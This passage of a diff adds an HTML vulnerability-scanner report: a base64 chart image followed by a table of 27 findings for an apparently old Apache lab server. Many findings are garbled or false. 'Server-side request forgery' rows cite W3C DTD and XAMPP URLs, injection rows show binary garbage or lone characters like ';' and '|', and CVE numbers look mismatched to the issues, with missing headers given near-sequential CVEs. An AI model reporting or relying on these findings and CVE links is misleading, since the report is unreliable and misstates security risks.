erLpBi7q+o5REiiCOrG5gL81oyaFfO/oy/UvTERDgKIDwbX54+PdwLLdTHfZ8ojcqb9C3Xd/WyYnFpiPBV4WEaMYpgTvnHQ4vdU+q6QgIcBRA+K7iDGnvatMpGoXldqr9nk/1WuVUfdt1tkY3KzIdCT5m13mDtDws88gLIiBtLNio3Ipc0zEQwCiA8F1bvzKdoNF5iuBnmlUxVd91fUtjEimCkKy2rXVfd/+53Ru8zy23UjNSTcdAAKMAwndtm286QZOx3C612/O5Xq2cqu+7vqVTGBG0tTnjE1Vm1ZiOAcMW7VlkOgICGAUQvqmuRtphv52f5Xap7Z7P9XLFVH3f9U2d2sy/7vuKhis/eaDeidtkOgZ8wLKsZaqsqzQdAwGKAgjftGuxVFtuOoUxniL4hV6quFGLu7xBEbQJKyZaD5zIeX/wqHZWa+nepaZjIEBRAOGbtn5tOoFPsNwutcmcq5cqbtSSLq/r9CSKYCBbPaGndgRz+B9SSFCITorvobA9K01HQYDiXsDwTTa4AORYWG6XWmfO0wv6UlldxuneknP1VX6i6VjwInevLnqsHXP+2VmbyBZKCW2ulNISDdu9RpE126W4zdKIv5qOhgBEAYTvKUqXCraaTuGTLLnVOnOe/qMvld3lDN2371zNy2tmOhYayuHQ8+MsOcWt2e0kNChUQ2I7KaXOoZTsreq0c8WBC5XslvK3Skndmj4gAhoFEL6Hw79HZMmtVplfaqa+Uk6X03XfvnM1Ny/JdCwcp5yzBmthxBrTMdAE2kW29Izy7SvU0Iw0RdRsO/Kbtn9DAYTXUQDheyiAR82SWy0zv9K/9bVyupym+/edpy8ogn7FapGsu/tw1W+gCnOEaUhMJ42qC1JK1hZ12Ln82Fey/RvpxD95PxxsjQII3+JySbt/MJ3C73iK4Nd6TvOV2/lUPVA6Xp9RBP3ClxPaqCiISZ8DSYeo1koJSVLKvgIN2ZWm8NoGntKS/r3kckpBDu8EBEQBhK/J2yhV7zOdwm9ZcqvF3vl6Rgt0V+dTfi6CyaZj4RCqT+qnl5pR/vxdhCNcQ2I6KqXO0qi9m9Vup5enbqkpk3J+lFr19+56YWsUQPiWjOM4PIIDeIrgAj2rBbq78yl6oGyCPs2lCPoSKyJcj4wsMB0Dx6ljVBulhDTTqJJ8nZCeprC6LY27wT0rKIDwKgogfMueg1wFhwZpvvcbPaNvdHfnU/Rg+Xh9nNPcdCRI2jShn34M5cIPfxERHKETYzoqpcatkXs3qe3OJj5VZc9KaejVTbtNBDQKIHwLI4CNJnnvN3pK3+jOTmM1vWKCPqIImtO5gx7ssM50ChxB5+i2SglOVEpxrk7YsVahzs3mwvDlGF5GAYTvqCiUCo5iSgQ0SHLWQs3QQt3ZaYweqpioDyiCTcuy9Po5EaoOcppOgt+IDI70jPJVO5Wyd7Na71xiOtIvCrZ59pGRTAAP76AAwnfsWSExEW6TScpK1b+Uqr93Gq2HKyZqTk4L05Fsoej0wfosmjt++Iqu9aN8ORq8Y61CnL46JY9bylwldTvddBAECAogfAeHf41IylqkJ7TIUwQrJ+r9bIpgY7ES4nXvwB2mY9haVHCkTvrfKF/mRrX0pVG+I9mzggIIr6EAwnfsoQCa1Cxrkf6pRfpbp5P1WNVEvZvV0nSkgPP9+V2U5WD0r6l1j26vlOA4pRTmaOD2tQpx+eoo3xHwJRleRAGEb3C5pMzVplNAUrOsb/WovtXtnUbp0arzKYJeUjeol55qQflrCjEh0TopuoNSqmo1MvMntdj5velI3pG5WnK7JcsynQQBgAII31C00zPZKXxGYtZ3elTf6faOKXqs+ny9k9XKdCT/FRKiJ8eWm04R0HrGdFCKI1YjC7I1cNdaBbt+Mh3J+6pLPBeDcF9geAEFEL4hv5EnUcVxS8z+Xo/oe93ecaQer75AsymCx2zX+EFaEcYItzfFhERr+M+jfCl7Nih553emIzWNvM0UQHgFBRC+Ic/g/Fo4KgnZi/WQFuuvHUfqn9Xn662s1qYj+QWrXWvd143bvTWUJcszyhcUo1EFe9U/fZ0c7gAc5TsSvizDSyiA8A3s1PxGQvZiTddi/bXjCD1Rc77e2NvGdCSf9v55iSqzck3H8EtxobEaEdVeIyurNTJjvZJ2fms6knn5W00nQICgAMI3MALod+Kzl+gBLdEtHYfrXzUX6vW9jAj+VtnogXo3jtG/o2XJUu/YjkqxopVSkKl+6evlcPO/3374sgwvoQDCN7BT81vx2T/ofv2gWzqcpCdrL9CsvW1NR/IJVky0HhyWaTqGz4sPjdOIqHZKqazSiIz1arZzkelIvq2AEUB4BwUQ5u3Lkqr3mU6BBorLWap7tVQ3dThRM2ov0Kt725mOZNTqib20I3iN6Rg+J8gKUp+YjkqxopSSv0d909cryL3edCz/UVUileZIMUzYjoahAMK8fA7/BpK4nGW6R8s8RbDuAr2Sab8i6O7VVY+1TTMdw2ckhsVrRGRbpVRUakTGOiXsSDUdyb/lb6YAosEogDAvj8O/gSg2Z5nu1jJN6zBMT9ddqJfsUgQdDs0c55bTxve1DrKC1Demk1KsSI3K263e6RsU5F5nOlbgyN8idTrZdAr4OQogzGMEMKDF5izXnVquG9sP1TPOC/ViZnvTkRpV9lmDlRphv0O/iWEJSolsq5SKco3YvVZxOxaajhS4uBIYXkABhHnFGaYToAnE5q7QP7RCN7YfomdcF+qFPR1MR/I6q0Wy7unjp/eZPUYOy6H+sZ000h2ulLzd6r1znSxxq7smUbDddAIEAAogzCvLNp0ATSgmd6X+rpWa2n6InnNdqOcDqAjOm9hGRUGBO21JUliiRka2UUp5mYbvXqu4HTtNR7KnUvaZaDgKIMwrzTGdAAbE5K7UHVqpG9qfoOfcF2pmRkfTkRqk+qR+ejkxsMpfsBWs/rEdNcodrpG56eq5c60spZmOhTL2mWg4CiDMcjml8jzTKWBQdO4q3a5Vur7dYM3U7/ScHxZBKyJcj4wsMB3DK5qHN9PIiNZKKS/V8F1rFbNjh+lI+K2KfM++M8hhOgn8GAUQZpXnSW6n6RTwAdF5q/VXrdaf2w3S87pIz/pREdw4ob9+DF1tOsZxCbaCNTC2k1JcoUrJTVePnWsk2e8iFr/idnn2nTEtTSeBH6MAwizOZcFvROet0a1aoz+3G6jnrYv0zO5OpiMdXpcOerCjf1380CIiSSnhrZRStk8n7V6raEb5/E9ZDgUQDUIBhFmcy4JDiMpL0y1K03XtBuoF63d6andn05EOZFl67ewI1Vi+PYodHBSswTGdleIKUUrODnXb6Z+jlfiV0hyplekQ8GcUQJhVmmU6AXxcVF6ablKa/tR2gF4IukgzfKgIFp5+gj6PTjMd46BaRSQrJbylRpaW6KTdaxVVzShfQOHLMxqIAgizuAIYRykyf62maa3+2La/Xgy6WE8aLoJWQrzuHbjNaIZfCwkK0eDYThrlDFZK9g512bnKdCQ0JgogGogCCLOYAxDHKDJ/nf5P63Rt23562XGxntjVxUiO787vomyH2XP/2kS2UEpYc43cV6wTM9YqspoJgm2DAogGogDCrMpi0wngpyLz12uq1uuatn31UtAkPbG76Ypg3aBeerpF05e/0KBQnRDbSSl1DqXkbFPnnSuaPAN8BNNnoYEogDCrttJ0Avi5iPwNmqoNuqZNX70SfJEe39VVktV4GwwJ0ZNjyxtv/b/RNrKlUsKaa1RJoYZmpCmixncOO8OgmgrTCeDnKIAwq5adGLwjomCDrtcGXdWmj14NvliP7+4qt9v7RTB9/CCtCGu8q2jDHGEaEtNJKXWWUrK3qePO5Y22LfixOr48o2EogDCrrsp0AgSYiIIf9Rfdo6ta99as4Iv16O5uXiuCVrvWur+b92/31j6ylVLCkpVSUqChu9IUXrvV69tAgKll34mGoQDCLEYA0UjCC37SdbpXU1r10mshk/SIF4rg++clqszKbXg2R5iGxnTWyDppVNYWtd+5rMHrhM3w5RkNRAGEWXyLRSMLL9yoP+le/aFVT70eOkkP7+p+XEWwbPQgvRu3/rhzdIxqrZTQJKUU52tIeprC6hjlQwNQANFAFECYxUUgaCLhhZv0R92nK1r11BuhF+uhXT2OughaMTG6f1jGMW0vwhGuYTGdlFLr1siszWq3c+nxxAYOji/PaCAKIMziEDCaWHjhJl2r+3VFqx56M3SSHjyKIrj6/J5KD15zxHV3jm6rkcEJnlG+nWkKdW7xVmxgf1wEggaiAMIsDmPAkLDCzbpa92tyyx56M/xiPZTeQ0530AHLuXp31WNt0g66jojgCJ0Y3Umjal0auXeT2uxc0sipgZ8xAogGogDCLA4Bw7Cwos26Wg9ocsvumh0+SQ/+ugg6HHr+DLecctcv3zW6nUYGxyulOE8n7EhTiHOzoeSwNUYA0UCW2+12H3kxoBE466QHmplOAeynJqGbZof/Xg+k99BLte/pb4M268SYjkqpdipl7ya1Kjq2cwGBRnN3oRTkMJ0CfooCCHPcbum+eNMpgIOqie+qrZHx6p69ViGuWtNxgAPdW2I6AfwYh4BhjmXJc8suvoPA94QWb1OfYtMpgENwhJpOAD934BnPQFPi8AUAHDtHmOkE8HMUQJhlUQAB4Jg5QkwngJ+jAMIsDmMAwLELZgQQDUMBhFnBFEAAOGaMAKKBKIAwKzjCdAIA8D+cA4gGogDCrJBw0wkAwP9w+gwaiAIIs4IpgABwzDh9Bg1EAYRZoVGmEwCA/+EQMBqIAgizIrkVHAAcs4h40wng5yiAMIsCCADHLirJdAL4OQogzIpKNp0AAPwP+040EAUQZvEtFgCOHQUQDUQBhFnsxADg2LHvRANRAGEW5wACwLGjAKKBKIAwi50YABw79p1oIAogzOIcQAA4dhRANBAFEGZFUgAB4NhYfHlGg1EAYVZwqBQebzoFAPiPiAQpyGE6BfwcBRDmJXYynQAA/Ed8O9MJEAAogDAvsYvpBADgP5p1NZ0AAYACCPOaUQAB4KhRAOEFFECYx84MAI4e+0x4AQUQ5nEIGACOHkdN4AUUQJjXrLPpBADgPxgBhBdQAGFeRAK3hAOAoxGZJIXHmU6BAEABhG/gMDAAHBmjf/ASCiB8A+e0AMCRUQDhJRRA+AZ2agBwZHxZhpdQAOEbWg00nQAAfF+LPqYTIEBQAOEb2gw2nQAAfB9fluElFED4hshEKb6D6RQA4LtiWkkxLUynQICgAMJ3tDnBdAIA8F2M/sGLKIDwHRwGBoBDaz3QdAIEEAogfEdrCiAAHBJHSeBFFED4jtYDJcthOgUA+CBLajvEdAgEEAogfEdolJTcw3QKAPA9zbp6bpsJeAkFEL6Fw8AAcKB2w0wnQIChAMK3tOUcFwA4QNuhphMgwFAA4Vs6jTadAAB8T4eRphMgwFAA4VuadZHi25tOAQC+I66dlNzddAoEGAogfE/nsaYTAIDv6MI+Ed5HAYTv6XKK6QQA4Du6nGo6AQIQBRC+p/NoyeKfJgDIcnj2iYCX8VsWviciQWo9yHQKADCvzWDm/0OjoADCN3EYGADYF6LRUADhm9jpAQDn/6HRUADhm9oOlUJjTKcAAHPC47j/LxoNBRC+yRHCic8A7K3TyVKQw3QKBCgKIHxXn/NNJwAAc3qeZzoBAhgFEL6r+5lScITpFADQ9ILDpZ5nm06BAEYBhO8Ki5a6nW46BQA0vW6nS2GcB43GQwGEb+MwMAA76nOB6QQIcBRA+LbuZ0ohUaZTAEDTCYny7PuARkQBhG8LjZS6n2E6BQA0nR5nevZ9QCOiAML3cSgEgJ30vdB0AtgABRC+r9sZTAoNwB7C4qSup5lOARugAML3hYR7DokAQKDreY4UHGY6BWyAAgj/MPBS0wkAoPH14/AvmgYFEP6h81gpoZPpFADQeOI7SJ1PMZ0CNkEBhH+wLOmEKaZTAEDjGXKlFMSvZTQN/qXBfwy6XHJwbgyAAOQI9ezjgCZCAYT/iGom9R5vOgUAeF/vCVJUkukUsBEKIPzLkKtMJwAA7xtytekEsBkKIPxLhxFSci/TKQDAe5r3kToMN50CNkMBhP9hFBBAIBnKPg1NjwII/zPg956bpQOAvwuNlvpPMp0CNkQBhP8Jj5X6X2Q6BQA0XP+LpTBudYmmRwGEfxr5f5LlMJ0CAI6fFSSddL3pFLApCiD8U2Jnqe8FplMAwPHrPVFK6mo6BWyKAgj/NeoWSZbpFABwHCzp5FtNh4CNUQDhv5r3knqeYzoFABy7HmdLLfqYTgEbowDCv4262XQCADh2jP7BMAog/FubE6TOY02nAICj1+VUqc1g0ylgcxRA+D++SQPwJyf/1XQCgAKIANAxRWp3kukUAHBkHUZy2zf4BAogAgPfqAH4A45YwEdQABEYup3m+WYNAL6qQ4rU5RTTKQBJFEAEktMfMJ0AAA7BksY9aDoEUI8CiMDR9gTPzPoA4Gv6T5JaDzKdAqhHAURgOfVuKSjEdAoA+EVwhGffBPgQCiACS7Mu0tCrTacAgF+MuEGKa2M6BbAfCiACz+jbpYgE0ykAQIpuIY2cZjoFcAAKIAJPZKI0+g7TKQBAGvsPKSzadArgABRABKah10hJ3U2nAGBnLfpKgy43nQI4KAogApMjWBr3sOkUAOzsjAekIH7NwjfxLxOBq9tpUp8LTKcAYEe9JzLpM3waBRCB7azHuCAEQNOKSJDOftx0CuCwKIAIbNHJ0hnTTacAYCdnPChFNzedAjgsCiAC36DLpM5jTKcAYAedx0iDJptOARwRBRD2cO4Mz2z8ANBYQiKl854ynQI4KhRA2ENiJ2ns30ynABDIxv5dSuhoOgVwVCiAsI/hN0itBphOASAQtR4knfQX0ymAo0YBhH0EOaTxz0hBwaaTAAgkQSHS+Gc9+xjAT1AAYS+tBkijbjGdAschc59Lkz+oVLPHShUxfZ/6zSzTyr3O+tc/2FirM94oV7PHSmXdt09p2c7DrO0XM5ZWq8ezZYqYvk/tnizVTfOqVFXnrn/9rXW1avdkqRIe3aebv6za773pxS51f6ZM+6rdv10t7CTlJqllX9MpgGPCUAjsZ/Tt0o5FUsZS00lwlIoq3Rr5SrnGdgrW3MsilRxpaWuhSwnhVv0y5TVupbQP1sV9LF37adVh1vaL2etrdcf8ar0yIUIj2jm0pcClKR9VyrKkf40LV36FS9d8WqlZEyLUOSFI58yu0CmdHDq3e4gk6S+fV+mR08IUG2YdYUsIWO1O9OxTAD9DAYT9BDmkC1+Snk+RqopNp8FReHRxtdrFBenVCb9cyd0pYf8DGJcPCJXkGZU7Wksy6jSyvUOX9vMUuo7xQbqkb4iWZXpGD3cUuRUXZmlSX8/rYzs5tDHPpXO7S2+vr1WIQ7qgV0iDPhv8WHicZ1/i4Fcp/A+HgGFP8e2k8U+bToGj9MnmOg1p5dBF71Wo+eOlGvSfMr24qqbB6x3RLlir9jq1vL7wufTFtjqd3c3zC71bYpAqat1ak+VUYaVbKzKd6t/CoaJKt+5aWKVnzwpvcAb4sfHPSPHtTacAjgtfW2BfvSdIJ0yRVs0ynQRHsKPIpZkra3Tz8FD9PSVMK/Y6deO8KoU6pD8MDD3u9V7aL0T5FS6lvFIut6Q6l3TdCSH6+6gwSVJChKXXJkboio8qVVnr1hUDQjSua7Cu/rhSNwwL1c5il8a/U6Fap3TvmDD9rjejgbYx5CrPPgTwUxRA2NuZj0i7l0l5G00nwWG43NKQ1g49dKpnxG1QK4c25Lr0/KraBhXA1PQ6PfRdjf59TrhObOPQtkKX/m9elR5YVK27RntK4Pm9QnT+rw7zLkqv07pcp545O1xdny7T2xdGqGW0pWEvlevkDg41j+LASsBr3lsa97DpFECDsKeCvYVESL97RQrmUJ4vaxVjqXfy/rurXklB2l1y9Of7HcxdC6t1ef8QXTM4VP1aOHR+rxA9dGqYHv6+Wi73gVf2Vte59ZcvqvSfcyO0rdClOpc0umOweiQ51L1ZkJbtOborj+HHQiKl370qhbDPgH+jAAItekvjpptOgcMY2c6hzQX7l70tBS51iGvYLqyi1q2g31zA67A8Txyk/+nBb6t1ZpdgDW7lkNMl1bl+WajWKTmZDSbwnfmw1Lyn6RRAg3EIGJCkoddIO7+TfvrIdBIcxE0nhWnEK+V66LtqXdwnRMsznXphdY1eOPeXq4ILK93aXeLS3lJPUdyc7/m7ZbSlltGeonjFh5VqE2Pp4dM8ozfndQ/Wv36o0aBWjvpDwHctrNJ5PYLl+E0z/CnPqXd/rNOaP0VJknomBSnIsvTy6hq1jLa0Kd+loa2ZCDig9Tnfc94wEAAst/tg33MBG6qpkF4ZJ2WvM50EB/HZllr9bUG1tha41CkhSDefFKprT/jl/L9ZaTW68uMD5/+7Z3So7h3jKXxjZpWrY3yQZk30FMc6l1vTv63RG+tqlFnqVnKkpfO6B2v6qeGK/9Ucg263W6NerdAdKaH1cwD+L9P1X1Spuk568JQwXTP4+M9HhI9r3ke6+ispLNp0EsArKIDAr5XskV4YK5Xnmk4CwFdEJEp/XCgldDSdBPAazgEEfi2urfT7tyRHmOkkAHxBULB00SzKHwIOBRD4rXbDpPNmmE4BwBecMV3qPNp0CsDrKIDAwQy8VBox1XQKACYNuUo66TrTKYBGwTmAwKG4XNLbk6StX5lOAqCpdTlFuvQ97vOLgMUIIHAoQUHShS9LST1MJwHQlJJ7es77o/whgFEAgcMJj5UufVeKbmk6CYCmEJXs+ZkPjzOdBGhUFEDgSBI7SZd/IIXHm04CoDGFx0mXf8gVv7AFCiBwNFr0kS57XwqJMp0EQGMIifL8jLfsZzoJ0CQogMDRajeUOQKBQOQI8/xstxtmOgnQZCiAwLHoMlb63cuSxT1fgYBgOTw/013Gmk4CNCkKIHCsep0njX9aknXERQH4Mkua8JznZxqwGQogcDwGTZbGTTedAkBDnPWoNPAS0ykAIyiAwPEafr00+g7TKQAcj7F3Sif+yXQKwBjuBAI01Lf/lL55wHQKAEdrzN+lMbebTgEYRQEEvGHp89K8OyTx4wT4Lksa95A0/C+mgwDGUQABb1nzpvTJVMntMp0EwG9ZQdJ5T0mDrzCdBPAJFEDAmzZ8IH3wR8lVazoJgP8JCpEueEHqe4HpJIDPoAAC3rZ5nvTeH6S6KtNJAARHSBe/LnU/w3QSwKdQAIHGsGOR9M6lUk2Z6SSAfYXGSJe+I3VMMZ0E8DkUQKCxZCyXZl8sVRaZTgLYT0SCNHmO1OYE00kAn0QBBBpTwXZPCSzYZjoJYB+JnaVL3pWSu5tOAvgsCiDQ2CqLpP/+Qdq5yHQSIPB1HOU55y8y0XQSwKdRAIGm4KyTvrhVWvWq6SRA4DphinT2PyVHiOkkgM+jAAJN6Yd/S1/dKbmdppMAgcNyeO7NfdKfTScB/AYFEGhqW76S3r9Kqik1nQTwf2Fx0u9ekbqdZjoJ4FcogIAJOT9Jb0+SinebTgL4r4RO0qXvSsk9TCcB/A4FEDClPF+ac420Y6HpJID/6TRaumgWF3sAx4kCCJjkdkvfPSEtfIjzAoGjYTmkMX+TRt0iBQWZTgP4LQog4At2/SDNuVral2k6CeC7YttIF74sdRhuOgng9yiAgK+oKJQ++rO0ZZ7pJIDv6X6WNPHfHPIFvIQCCPiaJc9K8++VXLWmkwDmOUKl0+9nihfAyyiAgC/KXCW9d6VUvMt0EsCcxM6eKV5aDzKdBAg4FEDAV1WVSF/cJq17x3QSoOn1/710zj+lsBjTSYCARAEEfN3mudKn06SybNNJgMYX21Y690mp+xmmkwABjQII+IPKImnuHYwGIoBZ0pCrpNPvY9QPaAIUQMCfbPlK+vxmqSTDdBLAe5p1lcY/I3UYYToJYBsUQMDfVJdJ3zwgLX9BcrtMpwGOX1CwNPwGz8TOIeGm0wC2QgEE/NWeldInN0q5P5pOAhy7lv2lCc9KrQaYTgLYEgUQ8GfOOmnVq55byVUWmk4DHFlEgjT6DmnoNZIj2HQawLYogEAgqCyWFj3mOSzMBNLwRUEh0rBrpdG3eUogAKMogEAgKdgufXWXtPlz00mAX/Q813M3j2ZdTCcB8DMKIBCIdiySvvy7lLPBdBLYWct+0riHpE4nm04C4DcogECgcrmkNW9I3zwoleeaTgM7iW4pnXqXNOBSKSjIdBoAB0EBBAJdTYW08mVpyTNSWY7pNAhkUc2lETd4LvAIjTKdBsBhUAABu6itlFa9Ji1+SirdazoNAklMa2nkjdIJU6SQCNNpABwFCiBgN3XV0urXPUWQO4qgIeLaSynTpEGTpeAw02kAHAMKIGBXzlop7S3pu39JxbtMp4E/SewspdwsDfi95AgxnQbAcaAAAnbnrJPWvycte17KSjOdBr6sRT/Pod6+F0pBDtNpADQABRDAL/aslJa/KP34oeSsNp0GviAoWOp5jnTidVKHEabTAPASCiCAA5Xne84TXPmqVLLbdBqYENVcGny5NORqKa6N6TQAvIwCCODQXC5p65eeUcHt30hidxHYLKnzaOmEKz2jfpzfBwQsCiCAo1OwXUqbLW14XypKN50G3hTXXup3oTT4Cs8FHgACHgUQwLHbs1Ja/77nXMGybNNpcDyiW0h9zvdc0NFumOk0AJoYBRDA8XO5pPTvPKOCP30iVRWbToTDiUiQeo33lL6Oo7hNG2BjFEAA3lFXI21fIG2YI22bL1UWmU4ESQqLk3qc6Sl9XU7hvD4AkiiAABqDyyVlrvIUwW1fS3vXSG6X6VT2YAVJrQZKXU+Vup4mtRkiOYJNpwLgYyiAABpfRaHnKuJt86VtC6TyXNOJAkt0S0/h63KK509koulEAHwcBRBA03K7pex10vaF0p4VngtKuJDk2EQle0b2OgyXupwqtexrOhEAP0MBBGBecYaUudJTBveskLLWSnVVplP5huAIqdUAqe0Qqc1gT/FL6GA6FQA/RwEE4HuctVL2es95hHvXSHmbpYKtUlWJ6WSNKzRGSuoqNe8ttTnBU/qa9+EcPgBeRwEE4D/KcqX8LVL+Vs+fgq2ex8W7/ecik6BgKb6DlNRNatbV8+d//x3T0nQ6ADZBAQTg/+qqPXcn2ZcplWZL+/Z6/i7NkioKpPI8z/2Nq0rUaLezCwqWIpOk6GTPfXSjm3vO1Ytu/vPjZCm2rZTYialYABhHAQRgH846qbJQqin3lMa6qsP8XSUFOSRHmBT8vz/hkiPU83dw6C+Pw+M9V95alulPCABHhQIIAABgM9wHCAAAwGYogAAAADZDAQQAALAZCiAAAIDNUAABAABshgIIAABgMxRAAAAAm6EAAjBq1qxZio+PP6b3TJkyRRMnTmyUPABgBxRAAI3mUEUtNTVVlmWpuLhYkyZN0pYtW5o+HADYWLDpAADsLSIiQhEREaZjAICtMAIIwKiDHQJ+8MEH1bx5c8XExOiaa67RHXfcoYEDBx7w3n/+859q1aqVmjVrpuuvv161tbVNExoA/BwFEIBPeeuttzR9+nQ9+uijWrVqldq3b6+ZM2cesNzChQu1fft2LVy4UK+99ppmzZqlWbNmNX1gAPBDHAIG0Kg+++wzRUdH7/ec0+k85PLPPPOMrr76al155ZWSpLvvvltfffWVysrK9lsuISFBzz77rBwOh3r27KlzzjlHCxYs0LXXXuv9DwEAAYYRQACNauzYsUpLS9vvz0svvXTI5Tdv3qxhw4bt99xvH0tSnz595HA46h+3atVKubm53gsOAAGMEUAAjSoqKkpdu3bd77k9e/Y0eL0hISH7PbYsSy6Xq8HrBQA7YAQQgE/p0aOHVqxYsd9zv30MAGgYRgAB+JSpU6fq2muv1ZAhQzRixAi9++67WrdunTp37mw6GgAEDAogAJ9y2WWXaceOHbr11ltVVVWliy++WFOmTNHy5ctNRwOAgGG53W636RAAcDinn366WrZsqTfeeMN0FAAICIwAAvApFRUVev755zVu3Dg5HA69/fbbmj9/vr7++mvT0QAgYDACCMCnVFZW6rzzztOaNWtUVVWlHj166M4779QFF1xgOhoABAwKIAAAgM0wDQwAAIDNUAABAABshgIIAABgMxRAAAAAm6EAAgAA2AwFEAAAwGYogAAAADZDAQQAALAZCiAAAIDNUAABAABshgIIAABgMxRAAAAAm6EAAgAA2AwFEAAAwGYogAAAADZDAQQAALAZCiAAAIDNUAABAABshgIIAABgMxRAAAAAm6EAAgAA2AwFEAAAwGYogAAAADZDAQQAALAZCiAAAIDNUAABAABshgIIAABgMxRAAAAAm6EAAgAA2AwFEAAAwGYogAAAADZDAQQAALAZCiAAAIDNUAABAABshgIIAABgMxRAAAAAm6EAAgAA2AwFEAAAwGYogAAAADZDAQQAALAZCiAAAIDNUAABAABshgIIAABgMxRAAAAAm6EAAgAA2AwFEAAAwGb+H8ZQMiXA45sPAAAAAElFTkSuQmCC" alt="Vuln Chart">
+
+        <h2>Detected Vulnerabilities</h2>
+        <table>
+            <tr><th>#</th><th>Type</th><th>Severity</th><th>Details</th><th>CVEs</th></tr>
+    
+            <tr>
+                <td>1</td>
+                <td>Default Credentials</td>
+                <td><span class='Critical'>Critical</span></td>
+                <td>Default credentials found: admin:admin</td>
+                <td>CVE-2023-28633</td>
+            </tr>
+        
+            <tr>
+                <td>2</td>
+                <td>Sensitive File Exposure</td>
+                <td><span class='High'>High</span></td>
+                <td>Sensitive file found: /phpinfo.php</td>
+                <td>CVE-2023-28634</td>
+            </tr>
+        
+            <tr>
+                <td>3</td>
+                <td>Missing Security Header: Strict-Transport-Security</td>
+                <td><span class='High'>High</span></td>
+                <td>The Strict-Transport-Security header is not set</td>
+                <td>CVE-2023-28625</td>
+            </tr>
+        
+            <tr>
+                <td>4</td>
+                <td>Missing Security Header: Content-Security-Policy</td>
+                <td><span class='High'>High</span></td>
+                <td>The Content-Security-Policy header is not set</td>
+                <td>CVE-2023-27535</td>
+            </tr>
+        
+            <tr>
+                <td>5</td>
+                <td>Missing Security Header: X-Frame-Options</td>
+                <td><span class='Medium'>Medium</span></td>
+                <td>The X-Frame-Options header is not set</td>
+                <td>CVE-2023-28626</td>
+            </tr>
+        
+            <tr>
+                <td>6</td>
+                <td>Missing Security Header: X-Content-Type-Options</td>
+                <td><span class='Medium'>Medium</span></td>
+                <td>The X-Content-Type-Options header is not set</td>
+                <td>CVE-2023-28627</td>
+            </tr>
+        
+            <tr>
+                <td>7</td>
+                <td>Missing Security Header: X-XSS-Protection</td>
+                <td><span class='Medium'>Medium</span></td>
+                <td>The X-XSS-Protection header is not set</td>
+                <td>CVE-2023-28628</td>
+            </tr>
+        
+            <tr>
+                <td>8</td>
+                <td>Information Disclosure</td>
+                <td><span class='Low'>Low</span></td>
+                <td>Server header reveals: Apache/2.2.8 (Ubuntu) DAV/2</td>
+                <td>CVE-2023-28629</td>
+            </tr>
+        
+            <tr>
+                <td>9</td>
+                <td>Command Injection vulnerability</td>
+                <td><span class='Critical'>Critical</span></td>
+                <td>;</td>
+                <td>CVE-2023-22374, CVE-2023-0266</td>
+            </tr>
+        
+            <tr>
+                <td>10</td>
+                <td>Server-Side Request Forgery vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td>http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd"</td>
+                <td>CVE-2023-35945, CVE-2023-27997</td>
+            </tr>
+        
+            <tr>
+                <td>11</td>
+                <td>SSL/TLS Not Available</td>
+                <td><span class='High'>High</span></td>
+                <td>Server does not support HTTPS or SSL/TLS is misconfigured</td>
+                <td>CVE-2023-23458</td>
+            </tr>
+        
+            <tr>
+                <td>12</td>
+                <td>Server-Side Request Forgery vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td>http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitiona</td>
+                <td>CVE-2023-35945, CVE-2023-27997</td>
+            </tr>
+        
+            <tr>
+                <td>13</td>
+                <td>SQL Injection vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td>'���<����O�_���� ���`����>�:����8+	ph��	��I�n</td>
+                <td>CVE-2023-20198, CVE-2023-20197</td>
+            </tr>
+        
+            <tr>
+                <td>14</td>
+                <td>Cross-site Scripting (XSS) vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td><tʤfm���cL���t٢����4� 9��n�#�nN���_��A����|Rޢ�M</td>
+                <td>CVE-2023-23529, CVE-2023-27898</td>
+            </tr>
+        
+            <tr>
+                <td>15</td>
+                <td>Server-Side Request Forgery vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td>http://www.apachefriends.org/en/xampp.html)</td>
+                <td>CVE-2023-35945, CVE-2023-27997</td>
+            </tr>
+        
+            <tr>
+                <td>16</td>
+                <td>SQL Injection vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td>exec/.'</td>
+                <td>CVE-2023-20198, CVE-2023-20197</td>
+            </tr>
+        
+            <tr>
+                <td>17</td>
+                <td>Cross-site Scripting (XSS) vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td><ul><li onclick=</td>
+                <td>CVE-2023-23529, CVE-2023-27898</td>
+            </tr>
+        
+            <tr>
+                <td>18</td>
+                <td>Local File Inclusion vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-25690, CVE-2023-27163</td>
+            </tr>
+        
+            <tr>
+                <td>19</td>
+                <td>Remote File Inclusion vulnerability</td>
+                <td><span class='Critical'>Critical</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-27163, CVE-2023-25690</td>
+            </tr>
+        
+            <tr>
+                <td>20</td>
+                <td>JWT Token Exposure</td>
+                <td><span class='Critical'>Critical</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-52425</td>
+            </tr>
+        
+            <tr>
+                <td>21</td>
+                <td>API Key Exposure</td>
+                <td><span class='Critical'>Critical</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-44487</td>
+            </tr>
+        
+            <tr>
+                <td>22</td>
+                <td>CORS Misconfiguration</td>
+                <td><span class='High'>High</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-45857</td>
+            </tr>
+        
+            <tr>
+                <td>23</td>
+                <td>Information Disclosure</td>
+                <td><span class='Medium'>Medium</span></td>
+                <td>Debug/Error information exposed</td>
+                <td>CVE-2023-28636</td>
+            </tr>
+        
+            <tr>
+                <td>24</td>
+                <td>SQL Injection vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-20198, CVE-2023-20197</td>
+            </tr>
+        
+            <tr>
+                <td>25</td>
+                <td>Cross-site Scripting (XSS) vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-23529, CVE-2023-27898</td>
+            </tr>
+        
+            <tr>
+                <td>26</td>
+                <td>Server-Side Request Forgery vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-35945, CVE-2023-27997</td>
+            </tr>
+        
+            <tr>
+                <td>27</td>
+                <td>Command Injection vulnerability</td>
+                <td><span class='Critical'>Critical</span></td>
+                <td>|</td>
